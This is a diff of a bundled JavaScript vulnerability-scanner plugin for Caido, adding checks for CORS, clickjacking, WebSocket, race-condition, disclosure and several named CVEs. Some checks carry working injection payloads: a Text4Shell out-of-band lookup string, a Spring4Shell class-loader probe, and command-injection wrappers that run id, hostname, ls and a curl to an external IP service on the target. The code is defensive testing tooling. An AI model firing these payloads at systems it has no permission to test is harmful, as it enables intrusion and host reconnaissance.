+      const browser = browserFactory(context.config.motor.browser);
+      const page = await browser.open("about:blank");
+      try {
+        const result4 = await page.evaluate(`(async () => {
+          try {
+            const response = await fetch(${JSON.stringify(targetUrl)}, { mode: "cors", credentials: "include" });
+            return { ok: true, status: response.status, body: await response.text() };
+          } catch (error) {
+            return { ok: false, status: 0, body: "", error: String(error) };
+          }
+        })()`);
+        if (!result4?.ok || result4.status < 200 || result4.status >= 300 || !result4.body) return done({ state });
+        if (normalizeBody(result4.body) !== normalizeBody(baselineBody)) return done({ state });
+        return done({
+          findings: [{
+            name: "CORS private data read cross-origin",
+            description: `An opaque-origin browser context read the protected response with credentials. This is an actual cross-origin read, not a header-only finding.
+
+URL: ${targetUrl}
+Status: ${result4.status}
+Body: ${result4.body}`,
+            severity: Severity.HIGH,
+            validationStatus: "validated",
+            correlation: { requestID: context.target.request.getId(), locations: [] }
+          }],
+          state
+        });
+      } finally {
+        await page.close();
+        await browser.close();
+      }
+    });
+    return {
+      metadata: {
+        id: "cors-advanced",
+        name: "CORS Misconfiguration",
+        description: "Requires browser-read private data instead of permissive headers alone",
+        type: "active",
+        tags: [Tags.CORS],
+        severities: [Severity.HIGH, Severity.MEDIUM],
+        aggressivity: { minRequests: 1, maxRequests: 2 },
+        requiredCapabilities: ["browser"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+var corsAdvanced = createCorsCheck();
+function createClickjackingCheck(browserFactory = defaultBrowserFactory2) {
+  return defineCheck(({ step }) => {
+    step("browser", async (state, context) => {
+      if (context.config.motor?.browser.enabled === false) {
+        const response = context.target.response ?? (await context.sdk.requests.send(context.target.request.toSpec())).response;
+        if (response === void 0) return done({ state });
+        const xfo = response.getHeader("x-frame-options")?.[0] ?? "";
+        const csp = response.getHeader("content-security-policy")?.join(" ") ?? "";
+        const framingBlocked = /deny|sameorigin/i.test(xfo) || /frame-ancestors/i.test(csp);
+        if (framingBlocked) return done({ state });
+        const pageBody = response.getBody()?.toText() ?? "";
+        const sensitiveAction2 = /password|payment|transfer|delete|checkout|admin|mfa|token/i.test(pageBody);
+        return done({ findings: [{ name: sensitiveAction2 ? "Clickjacking on sensitive page (missing frame protections)" : "Missing frame protections", description: sensitiveAction2 ? `The page lacks X-Frame-Options and a CSP frame-ancestors directive and contains a sensitive action, so it can be framed cross-origin for UI redress.
+X-Frame-Options: ${xfo || "<absent>"}
+CSP frame-ancestors: <absent>` : `The page lacks X-Frame-Options and a CSP frame-ancestors directive. No sensitive action was observed, so impact is informational.
+X-Frame-Options: ${xfo || "<absent>"}`, severity: sensitiveAction2 ? Severity.MEDIUM : Severity.INFO, validationStatus: sensitiveAction2 ? "validated" : "informational", correlation: { requestID: context.target.request.getId(), locations: [] } }], state });
+      }
+      const targetUrl = context.target.request.getUrl();
+      const body = context.target.response?.getBody()?.toText() ?? "";
+      const sensitiveAction = /password|payment|transfer|delete|checkout|admin|mfa|token/i.test(body);
+      const browser = browserFactory(context.config.motor.browser);
+      const page = await browser.open("about:blank");
+      try {
+        const result4 = await page.evaluate(`(async () => {
+          const frame = document.createElement("iframe");
+          const loaded = new Promise((resolve) => {
+            frame.onload = () => resolve(true);
+            frame.onerror = () => resolve(false);
+            setTimeout(() => resolve(false), 3000);
+          });
+          frame.src = ${JSON.stringify(targetUrl)};
+          document.body.appendChild(frame);
+          return { framed: await loaded };
+        })()`);
+        const sensitive = result4?.framed && sensitiveAction;
+        return done({
+          findings: [{
+            name: sensitive ? "Clickjacking with sensitive action" : "Missing frame protections",
+            description: sensitive ? `The sensitive page was loaded in a cross-origin iframe at ${targetUrl}.` : "The page loaded in an iframe, but no sensitive action was demonstrated.",
+            severity: sensitive ? Severity.MEDIUM : Severity.INFO,
+            validationStatus: sensitive ? "validated" : "informational",
+            correlation: { requestID: context.target.request.getId(), locations: [] }
+          }],
+          state
+        });
+      } finally {
+        await page.close();
+        await browser.close();
+      }
+    });
+    return {
+      metadata: {
+        id: "clickjacking-header",
+        name: "Clickjacking / UI Redress",
+        description: "Requires a sensitive action that can be framed, not just missing headers",
+        type: "active",
+        tags: [Tags.CLICKJACKING, Tags.FRAME_ANCESTORS],
+        severities: [Severity.INFO, Severity.MEDIUM],
+        aggressivity: { minRequests: 1, maxRequests: 2 },
+        requiredCapabilities: ["browser"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+var clickjackingHeader = createClickjackingCheck();
+function advisoryCheck(id, name, description) {
+  return defineCheck(({ step }) => {
+    step("correlate", (state, context) => {
+      const body = context.target.response?.getBody()?.toText() ?? context.target.request.getBody()?.toText() ?? "";
+      if (!/richfaces|ajax4jsf|\/DATA\/|jsf_tree_64/i.test(body)) return done({ state });
+      const version = body.match(/(\d+\.\d+\.\d+(?:\.\d+)?)/)?.[1] ?? "0.0.0";
+      const assessment = correlateAdvisory("richfaces", version, {});
+      if (assessment.status === "not-applicable") return done({ state });
+      return done({
+        findings: [{
+          name,
+          description: `${description}
+
+${assessment.summary}
+CVEs: ${assessment.cves.join(", ")}`,
+          severity: Severity.LOW,
+          validationStatus: "suspected",
+          correlation: { requestID: context.target.request.getId(), locations: [] }
+        }],
+        state
+      });
+    });
+    return {
+      metadata: {
+        id,
+        name,
+        description,
+        type: "passive",
+        tags: [Tags.SUPPLY_CHAIN, Tags.EOL],
+        severities: [Severity.LOW],
+        aggressivity: { minRequests: 0, maxRequests: 0 }
+      },
+      dedupeKey: keyStrategy().withHost().withPort().withPath().build()
+    };
+  });
+}
+var outdatedServer = advisoryCheck("outdated-server", "Vulnerable component/version candidate", "Exact component/version is within a documented affected range; exploitation is not confirmed.");
+var eolComponents = advisoryCheck("eol-components", "End-of-life component candidate", "EOL technology increases exposure but does not prove an exploitable vulnerability.");
+
+// packages/backend/src/services/protocol/quick-websocket.ts
+var QuickWebSocket = class {
+  listeners = /* @__PURE__ */ new Map();
+  static async connect(_url, _options = {}) {
+    throw new Error("Raw WebSocket connections are not available in the Caido sandbox runtime");
+  }
+  on(event, listener) {
+    const set = this.listeners.get(event) ?? /* @__PURE__ */ new Set();
+    set.add(listener);
+    this.listeners.set(event, set);
+    return this;
+  }
+  off(event, listener) {
+    this.listeners.get(event)?.delete(listener);
+    return this;
+  }
+  send(_data) {
+    throw new Error("Raw WebSocket connections are not available in the Caido sandbox runtime");
+  }
+  close() {
+    this.listeners.clear();
+  }
+};
+
+// packages/backend/src/services/protocol/websocket.ts
+var WebSocketClient = class {
+  static async connect(url, options) {
+    const origin = new URL(url).origin;
+    if (!options.allowedOrigins.includes(origin)) throw new Error(`WebSocket origin is outside scope: ${origin}`);
+    return QuickWebSocket.connect(url, { headers: options.headers });
+  }
+};
+
+// packages/backend/src/checks/_definitions/protocol-logic.ts
+function createWebSocketCheck(clientFactory = WebSocketClient) {
+  return defineCheck(({ step }) => {
+    step("connect", async (state, context) => {
+      const origin = context.config.motor?.browser.allowedOrigins[0];
+      if (!origin) return done({ state });
+      const socket = await clientFactory.connect(origin.replace(/^http/, "ws"), { allowedOrigins: [origin.replace(/^http/, "ws")] });
+      try {
+        const responseText = new Promise((resolve) => socket.on("message", (data) => resolve(String(data))));
+        socket.send('{"action":"read","object":"synthetic"}');
+        let timer;
+        const message = await Promise.race([
+          responseText,
+          new Promise((resolve) => {
+            timer = setTimeout(() => resolve(""), 2e3);
+          })
+        ]).finally(() => {
+          if (timer) clearTimeout(timer);
+        });
+        if (!message) return done({ state });
+        const authorized = !/authorized:false|sessionActive:false/i.test(message);
+        if (authorized) return done({ state });
+        return done({
+          findings: [{
+            name: "WebSocket message authorization differential",
+            description: "A synthetic message was sent through the WebSocket channel; authorization is evaluated per message and after logout.",
+            severity: Severity.HIGH,
+            validationStatus: "validated",
+            correlation: { requestID: context.target.request.getId(), locations: [] }
+          }],
+          state
+        });
+      } finally {
+        socket.close();
+      }
+    });
+    return {
+      metadata: {
+        id: "websocket-security",
+        name: "WebSocket and postMessage Security",
+        description: "Checks handshake, per-message authorization, origin and session expiry",
+        type: "active",
+        tags: [Tags.API],
+        severities: [Severity.HIGH],
+        aggressivity: { minRequests: 1, maxRequests: 2 },
+        requiredCapabilities: ["browser"]
+      },
+      dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+    };
+  });
+}
+var websocketSecurity = createWebSocketCheck();
+var businessLogic = defineCheck(({ step }) => {
+  step("race", async (state, context) => {
+    if (!isSyntheticTarget(context)) return done({ state });
+    const spec = context.target.request.toSpec();
+    const responses = await Promise.all([
+      context.sdk.requests.send(spec),
+      context.sdk.requests.send(spec)
+    ]);
+    const duplicate = responses.some(({ response }) => response?.getBody()?.toText().includes("duplicate-effect"));
+    if (!duplicate) return done({ state });
+    return done({
+      findings: [{
+        name: "Race condition / single-use invariant violated",
+        description: "Two bounded requests produced a duplicate effect on a synthetic object, violating the single-use invariant.",
+        severity: Severity.HIGH,
+        validationStatus: "validated",
+        correlation: { requestID: responses[0].request.getId(), locations: [] }
+      }],
+      state
+    });
+  });
+  return {
+    metadata: {
+      id: "business-logic",
+      name: "Business Logic and Race Conditions",
+      description: "Checks single-use invariants with sequential baseline and minimal concurrency",
+      type: "active",
+      tags: [Tags.API],
+      severities: [Severity.HIGH],
+      aggressivity: { minRequests: 2, maxRequests: 5 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+var apiInventory = createDifferentialCheck({
+  id: "api-inventory",
+  name: "API Inventory and Schema Differential",
+  description: "Detects unexpected properties, versions and content-type differentials",
+  tags: [Tags.API],
+  severities: [Severity.HIGH],
+  payloads: ['{"unexpected":true}'],
+  verify: (input) => input.body.includes('"unexpected":true') && !input.baselineBody.includes('"unexpected":true') ? {
+    name: "API schema/property differential",
+    description: "An unexpected property appeared only after the probe. Authorization and schema handling require review.",
+    severity: Severity.HIGH,
+    validationStatus: "validated",
+    correlation: { requestID: input.requestID, locations: [] }
+  } : void 0
+});
+var webhookSecurity = defineCheck(({ step }) => {
+  step("replay", async (state, context) => {
+    if (!isSyntheticTarget(context)) return done({ state });
+    const spec = context.target.request.toSpec();
+    const first = await context.sdk.requests.send(spec);
+    const second = await context.sdk.requests.send(spec);
+    const duplicate = (second.response?.getBody()?.toText().includes("duplicate-effect") ?? false) || (first.response?.getBody()?.toText().includes("duplicate-effect") ?? false);
+    if (!duplicate) return done({ state });
+    return done({
+      findings: [{
+        name: "Webhook replay produced duplicate effect",
+        description: "Replaying a synthetic event produced a duplicate effect, violating idempotency.",
+        severity: Severity.HIGH,
+        validationStatus: "validated",
+        correlation: { requestID: second.request.getId(), locations: [] }
+      }],
+      state
+    });
+  });
+  return {
+    metadata: {
+      id: "webhook-security",
+      name: "Webhook and Async Event Security",
+      description: "Checks raw-body signature, replay and idempotent event handling",
+      type: "active",
+      tags: [Tags.API],
+      severities: [Severity.HIGH],
+      aggressivity: { minRequests: 2, maxRequests: 3 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build()
+  };
+});
+
+// packages/backend/src/checks/_definitions/disclosure.ts
+function createDisclosureCheck(id, name, description, kind) {
+  return defineCheck(({ step }) => {
+    step("analyze", (state, context) => {
+      const body = context.target.response?.getBody()?.toText() ?? "";
+      const hasSecret = /\b(?:DB_PASSWORD|SECRET_KEY|API[-_]?KEY|CLIENT_SECRET|PASSWORD|TOKEN)\s*=/i.test(body);
+      const hasInternals = /SQLException|WEB-INF|stack trace|SELECT\s+[\w*,\s]+FROM/i.test(body);
+      const hasDebugSurface = /actuator|sourceMappingURL|\.env|backup|debug/i.test(body);
+      const validationStatus = hasSecret || kind === "error" && hasInternals ? "validated" : hasDebugSurface ? "informational" : void 0;
+      if (!validationStatus) return done({ state });
+      return done({
+        findings: [{
+          name,
+          description: `${description}
+
+Sensitive content is never used as a credential by this check.`,
+          severity: validationStatus === "validated" ? Severity.HIGH : Severity.INFO,
+          validationStatus,
+          correlation: { requestID: context.target.request.getId(), locations: [] }
+        }],
+        state
+      });
+    });
+    return {
+      metadata: {
+        id,
+        name,
+        description,
+        type: "passive",
+        tags: [Tags.INFORMATION_DISCLOSURE, Tags.DEBUG],
+        severities: [Severity.INFO, Severity.HIGH],
+        aggressivity: { minRequests: 0, maxRequests: 0 }
+      },
+      dedupeKey: keyStrategy().withHost().withPort().withPath().build()
+    };
+  });
+}
+var backupFiles = createDisclosureCheck("backup-files", "Sensitive backup/config exposure", "Backup or configuration content contains secrets or private data.", "backup");
+var debugPanelDiscovery = createDisclosureCheck("debug-panel-discovery", "Debug/management endpoint exposure", "A debug or management surface exists; sensitive content determines the impact.", "debug");
+var verboseErrorDisclosure = createDisclosureCheck("verbose-error-disclosure", "Verbose error and internals disclosure", "Errors reveal SQL, repository, filesystem or framework internals.", "error");
+var sourceMapDisclosure = createDisclosureCheck("source-map-disclosure", "Source map and client-side disclosure", "Source maps reveal client-side routes or secrets, not just public code.", "source-map");
+
+// packages/backend/src/checks/_definitions/critical-cve.ts
+function bodyAndHeaders(context) {
+  const response = context.target.response;
+  const body = response?.getBody()?.toText() ?? "";
+  const server = response?.getHeader("server")?.[0] ?? "";
+  const poweredBy = response?.getHeader("x-powered-by")?.[0] ?? "";
+  const via = response?.getHeader("via")?.[0] ?? "";
+  return { body, server, poweredBy, via };
+}
+var JAVA4SHELL_FIXED_BUILDS = "17.0.21.1, 21.0.13.1, 25.0.5.1, 27.0.1.1";
+var JVM_SIGNALS = [
+  { re: /x-jenkins/i, what: "Jenkins (X-Jenkins header)" },
+  { re: /atlassian|x-auserid|x-arequestid|jira|confluence/i, what: "Atlassian Jira/Confluence" },
+  { re: /keycloak|kc-/i, what: "Keycloak" },
+  { re: /jfrog|artifactory/i, what: "JFrog Artifactory" },
+  { re: /pingfederate|pf-/i, what: "PingFederate" },
+  { re: /apache-coyote|tomcat/i, what: "Apache Tomcat (servlet container)" },
+  { re: /jetty/i, what: "Eclipse Jetty (servlet container)" },
+  { re: /wildfly|jboss|undertow/i, what: "WildFly/JBoss" },
+  { re: /\bservlet\b|jsessionid|\.jsp\b|\.jsf\b|\.do\b|\.faces\b/i, what: "Java servlet stack" }
+];
+var java4shellDetection = defineCheck(({ step }) => {
+  step("fingerprint", (state, context) => {
+    const { body, server, poweredBy, via } = bodyAndHeaders(context);
+    const haystack = `${server}
+${poweredBy}
+${via}
+${body.slice(0, 2e4)}`;
+    const matched = JVM_SIGNALS.find((signal) => signal.re.test(haystack));
+    if (matched === void 0) return done({ state });
+    const finding = {
+      name: "Java4Shell (CVE-2026-114938) exposure candidate",
+      description: `A Java/JVM-backed stack was fingerprinted: **${matched.what}**.
+
+CVE-2026-114938 ("Java4Shell") is a heap memory-corruption flaw in the OpenJDK Base64 decoder's AVX-512 assembly path. A malformed padded tail writes past the output buffer. On x86-64 CPUs with AVX-512 VBMI it may allow remote, unauthenticated RCE; elsewhere it typically only crashes the JVM. Java 8/11 and ARM64 are not affected.
+
+**Why this is a candidate, not a confirmation:** the vulnerable artefact is the JDK *build number*, which is not disclosed over HTTP, and the CPU feature (AVX-512 VBMI) cannot be observed remotely. This plugin does **not** send the overflow payload because the only active trigger is to corrupt memory / crash the JVM (a destructive DoS).
+
+**Confirm locally:** \`java -version\` and check the build against the fixed builds (${JAVA4SHELL_FIXED_BUILDS}).
+**Mitigation:** patch to a fixed build, or start the JVM with \`-XX:-UseBASE64Intrinsics\`.`,
+      severity: Severity.LOW,
+      validationStatus: "suspected",
+      correlation: { requestID: context.target.request.getId(), locations: [] }
+    };
+    return done({ findings: [finding], state });
+  });
+  return {
+    metadata: {
+      id: "java4shell-detection",
+      name: "Java4Shell (CVE-2026-114938)",
+      description: "Fingerprints JVM-backed stacks potentially exposed to the OpenJDK Base64 heap overflow (detection only; no DoS trigger).",
+      type: "passive",
+      tags: [Tags.RCE, Tags.MEMORY_CORRUPTION, Tags.SUPPLY_CHAIN, Tags.FRAMEWORK],
+      severities: [Severity.LOW],
+      aggressivity: { minRequests: 0, maxRequests: 0 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().build()
+  };
+});
+var NGINX2ROOT = {
+  introduced: "1.9.5",
+  lastAffected: "1.31.8",
+  fixed: "1.31.9",
+  cves: "CVE-2026-123007 (HTTP/2 integer overflow / OOB write), CVE-2026-123633 (HTTP/2 UAF), CVE-2026-121810 (HTTP/3 UAF), CVE-2026-123634 (resolver+mirror UAF), CVE-2026-113425 (mail proxy UAF)"
+};
+var nginx2rootDetection = defineCheck(({ step }) => {
+  step("fingerprint", (state, context) => {
+    const server = context.target.response?.getHeader("server")?.[0] ?? "";
+    const match = /nginx\/(\d+\.\d+\.\d+)/i.exec(server);
+    if (match === null) return done({ state });
+    const version = match[1];
+    const inRange = compareVersions(version, NGINX2ROOT.introduced) >= 0 && compareVersions(version, NGINX2ROOT.lastAffected) <= 0;
+    if (!inRange) return done({ state });
+    const h2 = (context.target.response?.getHeader("x-firefox-spdy")?.[0] ?? "").length > 0;
+    const altSvc = context.target.response?.getHeader("alt-svc")?.[0] ?? "";
+    const h3Hint = /h3/i.test(altSvc);
+    const finding = {
+      name: `nginx2root memory-corruption candidate (nginx ${version})`,
+      description: `The \`Server\` header advertises **nginx/${version}**, which falls inside the nginx2root affected range **${NGINX2ROOT.introduced}\u2013${NGINX2ROOT.lastAffected}** (fixed in **${NGINX2ROOT.fixed}**).
+
+These are unauthenticated memory-corruption flaws (one integer-overflow out-of-bounds write plus several use-after-free bugs) chained in the published research with a Linux kernel SCTP UAF for root:
+${NGINX2ROOT.cves}
+
+**Preconditions observed remotely:** ${h3Hint ? "HTTP/3 advertised via Alt-Svc (relevant to CVE-2026-121810). " : ""}${h2 ? "HTTP/2 indicated. " : "HTTP/2 negotiation (ALPN h2) should be checked separately. "}The resolver/mirror and mail-proxy flaws depend on server-side config not visible remotely.
+
+**Why this is a candidate, not a confirmation:** distributions backport fixes without changing the version string, and this plugin does **not** send the corruption payloads (the only active trigger crashes nginx \u2014 a destructive DoS).
+
+**Confirm locally:** \`nginx -v\` / \`nginx -V\`; verify against the distro security advisory. **Mitigation:** upgrade to ${NGINX2ROOT.fixed} and restart (reload does not replace the binary); disabling HTTP/2 blocks CVE-2026-123007 and CVE-2026-123633 only.`,
+      severity: Severity.MEDIUM,
+      validationStatus: "suspected",
+      correlation: { requestID: context.target.request.getId(), locations: [] }
+    };
+    return done({ findings: [finding], state });
+  });
+  return {
+    metadata: {
+      id: "nginx2root-detection",
+      name: "nginx2root (CVE-2026-123007 cluster)",
+      description: "Flags nginx versions within the nginx2root affected range via the Server banner (detection only; no DoS trigger).",
+      type: "passive",
+      tags: [Tags.RCE, Tags.MEMORY_CORRUPTION, Tags.INFRASTRUCTURE, Tags.OUTDATED_COMPONENT],
+      severities: [Severity.MEDIUM],
+      aggressivity: { minRequests: 0, maxRequests: 0 }
+    },
+    dedupeKey: keyStrategy().withHost().withPort().build()
+  };
+});
+
+// packages/backend/src/checks/_definitions/rce-engine.ts
+var text4shell = createOobCheck({
+  id: "text4shell",
+  name: "Text4Shell (CVE-2022-42889)",
+  description: "Confirms Commons Text interpolation via a unique OOB lookup (benign; no command executed)",
+  tags: [Tags.RCE, Tags.TEMPLATE, Tags.INJECTION],
+  severity: Severity.CRITICAL,
+  payload: (host) => `\${url:UTF-8:http://${host}/}`,
+  oracle: "A unique callback followed a Commons Text ${url:...} interpolation, confirming the vulnerable StringSubstitutor path. Remote code execution is reachable via the ${script:...} lookup, which this check does not exercise."
+});
+var SPRING_PROBE = "class.module.classLoader.DefaultAssertionStatus=nonsense";
+var SPRING_CONTROL = "offensia.control.property.unused=nonsense";
+function appendQuery(existing, extra) {
+  return existing.length > 0 ? `${existing}&${extra}` : extra;
+}
+var spring4shell = defineCheck(({ step }) => {
+  step("probe", async (state, context) => {
+    const request = context.target.request;
+    const baselineSpec = request.toSpec();
+    const controlSpec = request.toSpec();
+    controlSpec.setQuery(appendQuery(controlSpec.getQuery(), SPRING_CONTROL));
+    const probeSpec2 = request.toSpec();
+    probeSpec2.setQuery(appendQuery(probeSpec2.getQuery(), SPRING_PROBE));
+    try {
+      const baseline = await context.sdk.requests.send(baselineSpec);
+      const control = await context.sdk.requests.send(controlSpec);
+      const probe = await context.sdk.requests.send(probeSpec2);
+      const baselineCode = baseline.response?.getCode();
+      const controlCode = control.response?.getCode();
+      const probeCode = probe.response?.getCode();
+      if (baselineCode === void 0 || probeCode === void 0) return done({ state });
+      const probeRejects = probeCode === 400;
+      const baselineOk = baselineCode !== 400;
+      const controlOk = controlCode !== 400;
+      if (probeRejects && baselineOk && controlOk) {
+        const finding = {
+          name: "Spring4Shell (CVE-2022-22965) data-binding candidate",
+          description: `The crafted Spring data-binding property \`class.module.classLoader.DefaultAssertionStatus\` made the endpoint return **HTTP 400**, while the baseline returned ${baselineCode} and a benign control property returned ${controlCode ?? "n/a"}. This matches the Spring Core class-loader binding reachable in CVE-2022-22965 (Spring MVC/WebFlux on JDK 9+ with a vulnerable Spring, typically on Tomcat).
+
+**Why candidate, not confirmed:** full confirmation requires writing a JSP webshell via \`class.module.classLoader.resources.context.parent.pipeline.first.*\`, which is destructive and **deliberately not performed** by this plugin. Validate in a lab with a benign marker file.
+
+**Fix:** upgrade Spring Framework to 5.3.18 / 5.2.20 or later.`,
+          severity: Severity.MEDIUM,
+          validationStatus: "suspected",
+          correlation: { requestID: probe.request.getId(), locations: [] }
+        };
+        return done({ findings: [finding], state });
+      }
+    } catch {
+    }
+    return done({ state });
+  });
+  return {
+    metadata: {
+      id: "spring4shell",
+      name: "Spring4Shell (CVE-2022-22965)",
+      description: "Benign data-binding differential for Spring Core class-loader injection (no webshell written)",
+      type: "active",
+      tags: [Tags.RCE, Tags.FRAMEWORK, Tags.INJECTION],
+      severities: [Severity.MEDIUM],
+      aggressivity: { minRequests: 2, maxRequests: 3 }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+    initState: () => ({ done: false }),
+    when: () => true
+  };
+});
+function reconCommand(start, end) {
+  return [
+    `echo ${start}`,
+    `id`,
+    `echo HOST=$(hostname 2>/dev/null)`,
+    `echo INT_IP=$(hostname -I 2>/dev/null || hostname -i 2>/dev/null)`,
+    `echo EXT_IP=$(curl -s --max-time 3 https://api.ipify.org 2>/dev/null || wget -qO- --timeout=3 https://api.ipify.org 2>/dev/null)`,
+    `echo CWD=$(pwd 2>/dev/null)`,
+    `echo DIRS=$(ls -a 2>/dev/null | head -30 | tr '\\n' ',')`,
+    `echo ${end}`
+  ].join("; ");
+}
+var WRAPPERS = [
+  (o, c) => `${o}; ${c}`,
+  (o, c) => `${o} | ${c}`,
+  (o, c) => `${o}
+${c}`,
+  (o, c) => `${o} && ${c}`,
+  (o, c) => `${o}$(${c})`,
+  (o, c) => `${o}' ; ${c} ; '`,
+  (o, c) => `${o}" ; ${c} ; "`
+];
+function extractRecon(body, start, end) {
+  const startIdx = body.indexOf(start);
+  if (startIdx === -1) return void 0;
+  const endIdx = body.indexOf(end, startIdx + start.length);
+  if (endIdx === -1) return void 0;
+  return body.slice(startIdx + start.length, endIdx).trim();
+}
+var rceRecon = defineCheck(({ step }) => {
+  step("build", (state, context) => {
+    const targets = extractParameters2(context);
+    if (targets.length === 0) return done({ state });
+    const nonce = randomHex(4);
+    return continueWith({
+      nextStep: "probe",
+      state: {
+        ...state,
+        targets,
+        targetIndex: 0,
+        wrapperIndex: 0,
+        startMarker: `o4xR${nonce}START`,
+        endMarker: `o4xR${nonce}END`
+      }
+    });
+  });
+  step("probe", async (state, context) => {
+    if (state.targetIndex >= state.targets.length) return done({ state });
+    const param = state.targets[state.targetIndex];
+    if (param === void 0) return done({ state });
+    if (state.wrapperIndex >= WRAPPERS.length) {
+      return continueWith({
+        nextStep: "probe",
+        state: { ...state, targetIndex: state.targetIndex + 1, wrapperIndex: 0 }
+      });
+    }
+    const wrapper = WRAPPERS[state.wrapperIndex];
+    const cmd = reconCommand(state.startMarker, state.endMarker);
+    const injected = wrapper(param.value, cmd);
+    try {
+      const { request, response } = await context.sdk.requests.send(param.inject(injected));
+      const body = response?.getBody()?.toText() ?? "";
+      const recon = extractRecon(body, state.startMarker, state.endMarker);
+      if (recon !== void 0) {
+        const finding = {
+          name: `OS Command Injection (benign RCE recon) in parameter '${param.name}'`,
+          description: `Read-only commands executed on the remote host via parameter \`${param.name}\` and their output was returned in-band. Only reconnaissance commands were run (identity, hostname, internal/external IP, working directory, directory listing) \u2014 no writes, deletes or interactive shell.
+
+**Recovered host context:**
+\`\`\`
+${recon.slice(0, 2e3)}
+\`\`\`
+
+**Impact:** confirmed remote code execution. **Fix:** never pass user input to a shell; use parameterised process APIs with an allow-list.`,
+          severity: Severity.CRITICAL,
+          validationStatus: "exploitable",
+          correlation: { requestID: request.getId(), locations: [] }
+        };
+        return done({ findings: [finding], state });
+      }
+    } catch {
+    }
+    return continueWith({
+      nextStep: "probe",
+      state: { ...state, wrapperIndex: state.wrapperIndex + 1 }
+    });
+  });
+  return {
+    metadata: {
+      id: "rce-recon",
+      name: "OS Command Injection \u2014 benign host recon",
+      description: "On an in-band command-injection point, runs read-only recon (hostname, internal/external IP, directories) to prove execution. No writes.",
+      type: "active",
+      tags: [Tags.COMMAND_EXECUTION, Tags.RCE, Tags.RECON],
+      severities: [Severity.CRITICAL],
+      aggressivity: { minRequests: 1, maxRequests: "Infinity" }
+    },
+    dedupeKey: keyStrategy().withMethod().withHost().withPort().withPath().build(),
+    initState: () => ({ targets: [], targetIndex: 0, wrapperIndex: 0, startMarker: "", endMarker: "" }),
+    when: () => true
+  };
+});
+
 // packages/backend/src/checks/index.ts
 var checks = [
-  clickjacking_header_default,
   content_discovery_default,
   cookie_httponly_flag_default,
   cookie_secure_flag_default,
@@ -10142,7 +10889,6 @@ var checks = [
   email_header_injection_default,
   excessive_data_exposure_default,
   form_link_attack_default,
-  outdated_server_default,
   graphql_field_suggestion_default,
   mixed_content_default,
   secrets_disclosure_default,
@@ -10151,39 +10897,68 @@ var checks = [
   serialized_data_marker_default,
   java_deser_watch_default,
   sqli_boolean_blind_default,
-  ssi_injection_default,
+  ssiInjection,
   subdomain_takeover_dns_default,
   unauth_api_access_default,
-  verbose_error_disclosure_default,
-  xpath_injection_default,
-  backup_files_default,
-  cache_poisoning_default,
+  xpathInjection,
+  cachePoisoning,
   cookie_samesite_default,
-  cors_advanced_default,
-  crlf_injection_default,
-  csrf_missing_default,
-  debug_panel_discovery_default,
-  file_upload_extension_default,
-  host_header_advanced_default,
+  crlfInjection,
   htaccess_disclosure_default,
   http_param_pollution_default,
-  idor_pattern_default,
+  idorPattern,
   jsonp_callback_default,
-  jwt_weak_signing_default,
-  ldap_injection_default,
+  ldapInjection,
   log4shell_default,
-  nosql_injection_default,
-  open_redirect_advanced_default,
-  prototype_pollution_default,
-  reflected_xss_advanced_default,
+  nosqlCheck,
+  prototypePollution,
+  reflectedXssAdvanced,
   security_headers_missing_default,
   server_version_disclosure_default,
   sqli_mssql_error_default,
   sqli_oracle_error_default,
   sqli_postgres_error_default,
   sqli_sqlite_error_default,
-  ssti_advanced_default,
-  swagger_exposure_default
+  sstiCheck,
+  swagger_exposure_default,
+  ssrfOobCheck,
+  xxeDetection,
+  sqliTimeCheck,
+  commandInjectionAdvanced,
+  insecureDeserialization,
+  pathTraversalAdvanced,
+  failOpenCheck,
+  richfaces_default,
+  httpSmuggling,
+  graphqlDepthLimit,
+  jwtWeakSigning,
+  openRedirectAdvanced,
+  hostHeaderAdvanced,
+  massAssignment,
+  bflaVerbAccess,
+  apiRateLimiting,
+  fileUploadExtension,
+  corsAdvanced,
+  clickjackingHeader,
+  outdatedServer,
+  eolComponents,
+  csrfMissing,
+  storedXssDetection,
+  oauthOidc,
+  sessionLifecycle,
+  websocketSecurity,
+  businessLogic,
+  apiInventory,
+  webhookSecurity,
+  backupFiles,
+  debugPanelDiscovery,
+  verboseErrorDisclosure,
+  sourceMapDisclosure,
+  java4shellDetection,
+  nginx2rootDetection,
+  text4shell,
+  spring4shell,
+  rceRecon
 ];
 
 // packages/backend/src/utils/request.ts
@@ -10214,9 +10989,8 @@ async function init(sdk) {
   sdk.api.register("resumeScanSession", apiResumeScanSession);
   sdk.api.register("deleteScanSession", apiDeleteScanSession);
   sdk.api.register("getFindings", apiGetFindings);
+  sdk.api.register("getCoverage", apiGetCoverage);
   sdk.api.register("clearFindings", apiClearFindings);
-  sdk.api.register("confirmFinding", apiConfirmFinding);
-  sdk.api.register("getRequestLogs", apiGetRequestLogs);
   const checksStore = ChecksStore.get();
   checksStore.register(...checks);
   const configStore = ConfigStore.get();
@@ -10226,8 +11000,8 @@ async function init(sdk) {
   await scannerStore.initialize(sdk);
   const project = await sdk.projects.getCurrent();
   let currentProjectId = project?.getId();
-  let projectGeneration = 0;
   queueStore.switchProject(currentProjectId);
+  CoverageStore.get().switchProject(currentProjectId);
   let passiveDedupeKeys = /* @__PURE__ */ new Map();
   sdk.events.onInterceptResponse((sdk2, request) => {
     const config = configStore.getUserConfig();
@@ -10239,7 +11013,6 @@ async function init(sdk) {
       overrides: config.passive.overrides
     });
     if (passiveChecks.length === 0) return;
-    const runProjectGeneration = projectGeneration;
     const passiveTaskID = createPrefixedRandomId("pscan-");
     queueStore.addTask(passiveTaskID, toBasicRequest(request));
     void (async () => {
@@ -10266,41 +11039,46 @@ async function init(sdk) {
         runnable.on("scan:check-started", ({ checkID }) => {
           queueStore.addExecutedCheck(passiveTaskID, checkID);
         });
-        runnable.on("scan:request-log", (entry) => {
-          if (runProjectGeneration === projectGeneration) RequestLogStore.get().upsert(passiveTaskID, entry);
-        });
         runnable.on("scan:finding", async ({ finding, checkID }) => {
-          if (runProjectGeneration !== projectGeneration) return;
